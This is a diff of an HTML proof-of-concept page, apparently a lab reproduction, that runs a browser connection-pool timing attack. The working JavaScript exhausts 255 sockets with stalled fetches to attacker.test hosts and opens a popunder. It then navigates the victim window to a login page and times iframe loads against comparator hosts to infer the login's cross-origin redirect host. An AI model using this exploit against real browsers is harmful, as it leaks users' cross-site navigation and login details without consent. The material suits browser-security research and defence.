@@ -5,118 +5,146 @@
     <meta name="viewport" content="width=device-width, initial-scale=1">
     <title>Lab08 Redirect Host PoC</title>
     <style>
-      body {
-        max-width: 840px;
-        margin: 40px auto;
-        font-family: system-ui, sans-serif;
-        line-height: 1.5;
-      }
-
-      pre {
-        white-space: pre-wrap;
-        background: #f4f4f4;
-        padding: 16px;
-      }
+      body { max-width: 840px; margin: 40px auto; font-family: system-ui, sans-serif; line-height: 1.5; }
+      pre { white-space: pre-wrap; background: #f4f4f4; padding: 16px; }
     </style>
   </head>
   <body>
     <h1>Redirect-host connection pool PoC</h1>
-    <p>
-      This local page preserves the fixed upstream-style choreography and uses
-      only local Docker DNS names.
-    </p>
-    <button id="run" type="button">Run fixed gate</button>
+    <p>Click once to create the upstream-style popunder and start one fixed comparison.</p>
+    <button id="start" type="button">Start upstream-adapted PoC</button>
     <pre id="log">idle</pre>
 
     <script>
       const SOCKETLIMIT = 255;
-      const HOLDER_PATH = '/sleep1234';
-      const BLOCKER_URL = 'http://sleep1234.attacker.test/sleep1234';
+      const HOLD_PATH = '/sleep1234';
       const COMPARATOR_URL = 'http://ajjjjjjj.attacker.test/ajjjjjjj';
-      const CLOCK_URL = 'http://clock500.attacker.test/clock500';
+      const LOW_CLOCK_URL = 'http://00000000000000000000.attacker.test/ssleep/500';
       const VICTIM_URL = 'http://auth.victim.test/login';
-      const HOLDERS = Array.from({ length: SOCKETLIMIT }, (_, index) => `${index}.attacker.test`);
       const controllers = [];
       const logNode = document.getElementById('log');
+      let cacheBustCounter = 0;
+      let w;
+
+      const sleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
+
+      function cacheBust(url) {
+        const separator = url.includes('?') ? '&' : '?';
+        const token = globalThis.crypto?.randomUUID?.()
+          ?? `${Date.now().toString(36)}-${++cacheBustCounter}`;
+        return `${url}${separator}cb=${token}`;
+      }
 
       function log(line) {
         logNode.textContent += `\n${line}`;
       }
 
-      function sleep(ms) {
-        return new Promise((resolve) => {
-          setTimeout(resolve, ms);
-        });
-      }
-
-      function cacheBust(url) {
-        const separator = url.includes('?') ? '&' : '?';
-        return `${url}${separator}cb=${crypto.randomUUID()}`;
-      }
-
-      async function blockSocket(host) {
+      function fetchSleepLong(index) {
         const controller = new AbortController();
-        controllers.push(controller);
-        fetch(cacheBust(`http://${host}${HOLDER_PATH}`), {
-          cache: 'no-store',
+        fetch(cacheBust(`http://sleep${index}.attacker.test${HOLD_PATH}`), {
           mode: 'no-cors',
           signal: controller.signal
         }).catch(() => {});
+        return controller;
+      }
+
+      async function blockSocket(index) {
+        const controller = fetchSleepLong(index);
         await sleep(0);
+        return controller;
       }
 
       async function exhaustSockets() {
         for (let index = 0; index < SOCKETLIMIT; index += 1) {
-          await blockSocket(HOLDERS[index]);
+          controllers.push(await blockSocket(index));
         }
       }
 
-      function addFrame(url) {
-        const frame = document.createElement('iframe');
-        frame.src = cacheBust(url);
-        frame.hidden = true;
-        document.body.append(frame);
-        return frame;
-      }
-
-      async function timeComparator() {
-        return new Promise((resolve) => {
-          const start = performance.now();
-          const frame = addFrame(COMPARATOR_URL);
-          frame.addEventListener('load', () => {
-            resolve(performance.now() - start);
-          }, { once: true });
+      function clearIframes() {
+        document.querySelectorAll('iframe').forEach((iframe) => {
+          iframe.src = 'about:blank';
+          iframe.remove();
         });
       }
 
-      async function runGate() {
-        logNode.textContent = 'starting';
-        const popup = window.open('about:blank', 'lab08-victim-popup', 'popup,width=640,height=480');
-        if (!popup) {
+      function loadIframe(url, name) {
+        return new Promise((resolve) => {
+          const iframe = document.createElement('iframe');
+          const start = performance.now();
+          const cleanup = () => {
+            const elapsed = performance.now() - start;
+            iframe.src = 'about:blank';
+            iframe.remove();
+            resolve(elapsed);
+          };
+          iframe.name = name;
+          iframe.hidden = true;
+          iframe.addEventListener('load', cleanup, { once: true });
+          iframe.addEventListener('error', cleanup, { once: true });
+          iframe.src = cacheBust(url);
+          document.body.append(iframe);
+        });
+      }
+
+      async function testRedirectHost() {
+        clearIframes();
+
+        // 1–3: isolate the first auth request while keeping its redirect pending.
+        let block = fetchSleepLong(1234);
+        await sleep(20);
+        w.location = cacheBust(VICTIM_URL);
+        await sleep(100);
+        block.abort();
+        block = fetchSleepLong(1234);
+
+        // 4–5: race the redirect host against the lexicographic midpoint.
+        await sleep(20);
+        const comparator = loadIframe(COMPARATOR_URL, 'win1');
+        await sleep(100);
+        block.abort();
+        block = fetchSleepLong(1234);
+
+        // 6–7: the low host always wins; its 500 ms response bounds the comparator.
+        void loadIframe(LOW_CLOCK_URL, 'win2');
+        await sleep(100);
+        block.abort();
+        block = fetchSleepLong(1234);
+        await sleep(500);
+        block.abort();
+
+        return comparator;
+      }
+
+      async function main() {
+        document.getElementById('start').disabled = true;
+        logNode.textContent = 'exhausting pool';
+        await exhaustSockets();
+        log('running fixed redirect-host comparison');
+        const result = await testRedirectHost();
+        log(`result=${result.toFixed(2)}ms`);
+        log(`result > 500 => ${result > 500}`);
+      }
+
+      function popunder() {
+        if (window.opener) {
+          w = window.opener;
+          main().catch((error) => log(`error=${error.message}`));
+          return;
+        }
+        w = window.open(`${location.href}#1`, '_blank');
+        if (!w) {
           log('popup precondition failed');
           return;
         }
-
-        await exhaustSockets();
-        addFrame(BLOCKER_URL);
-        await sleep(50);
-        popup.location = cacheBust(VICTIM_URL);
-        await sleep(50);
-        addFrame(CLOCK_URL);
-        const result = await timeComparator();
-        const reproduced = result > 500;
-        controllers.forEach((controller) => controller.abort());
-        popup.close();
-        log(`result=${result.toFixed(2)}ms`);
-        log(`result > 500 => ${reproduced}`);
+        location = 'about:blank';
       }
 
-      document.getElementById('run').addEventListener('click', () => {
-        runGate().catch((error) => {
-          log(`error=${error.message}`);
-          controllers.forEach((controller) => controller.abort());
-        });
-      });
+      document.getElementById('start').addEventListener('click', popunder);
+
+      if (location.hash && window.opener) {
+        w = window.opener;
+        main().catch((error) => log(`error=${error.message}`));
+      }
     </script>
   </body>
 </html>
